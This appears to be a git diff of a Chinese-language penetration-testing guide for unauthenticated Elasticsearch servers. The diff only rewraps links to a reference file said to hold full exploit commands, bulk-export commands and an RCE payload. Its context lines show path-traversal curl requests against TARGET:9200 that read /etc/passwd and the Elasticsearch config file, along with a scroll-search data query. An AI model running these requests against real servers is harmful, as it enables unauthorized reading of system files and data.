@@ -14,7 +14,8 @@ Elasticsearch 默认监听 9200 端口且无认证保护，暴露在网络上时
 
 ## ⛔ 深入参考（必读）
 
-- 完整利用命令和 payload → 读 [references/attack-techniques.md](references/attack-techniques.md)
+- 完整利用命令和 payload → 读
+  [references/attack-techniques.md](references/attack-techniques.md)
 
 ---
 
@@ -171,7 +172,8 @@ curl -X POST http://TARGET:9200/_search/scroll \
   }'
 ```
 
-→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取 elasticdump 批量导出命令
+→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取
+elasticdump 批量导出命令
 
 ---
 
@@ -219,7 +221,8 @@ curl http://TARGET:9200/_plugin/head/../../../../../../etc/passwd
 curl http://TARGET:9200/_plugin/head/../../../../../../etc/elasticsearch/elasticsearch.yml
 ```
 
-→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取完整 RCE payload
+→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取完整 RCE
+payload
 
 ---
 
